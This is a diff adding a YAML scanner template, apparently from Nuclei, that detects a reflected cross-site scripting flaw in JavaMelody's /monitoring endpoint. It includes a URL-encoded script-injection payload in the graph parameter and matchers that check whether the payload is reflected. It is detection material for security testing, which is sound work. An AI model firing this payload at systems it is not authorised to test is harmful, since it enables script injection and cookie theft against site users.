@@ -1,0 +1,36 @@
+id: java-melody-xss
+name: JavaMelody - Cross-Site Scripting
+author: kailashbohara
+severity: high
+description: JavaMelody contains a cross-site scripting vulnerability via the monitoring parameter. An attacker can execute arbitrary script in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- xss
+- javamelody
+- vuln
+- nuclei
+references:
+- https://github.com/Hurdano/JavaMelody-XSS
+- https://github.com/javamelody/javamelody/pull/555
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /monitoring?part=graph&graph=usedMemory%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
